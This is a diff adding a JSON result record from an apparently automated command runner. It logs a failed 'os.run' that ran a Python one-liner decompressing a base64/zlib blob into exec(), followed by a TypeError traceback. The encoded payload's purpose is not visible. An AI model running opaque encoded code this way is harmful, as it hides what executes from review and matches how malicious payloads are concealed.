@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-v6words-peek-001",
+  "replyTo": "task-20261202-v6words-peek-001",
+  "cmd": "os.run",
+  "ok": false,
+  "at": "2026-12-02T14:58:11.830251+00:00",
+  "result": {
+    "ok": false,
+    "exit_code": 1,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp9zLEKwjAUheG9T3FxuQmYVLSIlBYEN1dH6VBNU1L03pqmtiB9d+lUJ6dzhp/PPVv2AZqOKRryefSDSyO4rUjgKY3PjvpOXUoyNx7j917Vnl96DnFd0Z2NozrHPtgDShm13lEQCKgbdiTs6jNecWBvsJiO8+9C6QMWqd7aaQWWPYzgCAZwFnZJthRZslk8pRT+x38tKb9WlkWY')).decode())\n",
+    "stderr": "Traceback (most recent call last):\n  File \"<string>\", line 1, in <module>\n    exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp9zLEKwjAUheG9T3FxuQmYVLSIlBYEN1dH6VBNU1L03pqmtiB9d+lUJ6dzhp/PPVv2AZqOKRryefSDSyO4rUjgKY3PjvpOXUoyNx7j917Vnl96DnFd0Z2NozrHPtgDShm13lEQCKgbdiTs6jNecWBvsJiO8+9C6QMWqd7aaQWWPYzgCAZwFnZJthRZslk8pRT+x38tKb9WlkWY')).decode())\n    ~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<string>\", line 3, in <module>\n  File \"<string>\", line 3, in <genexpr>\nTypeError: string indices must be integers, not 'str'\n",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-182811.log",
+    "duration_ms": 1632,
+    "success": false
+  }
+}
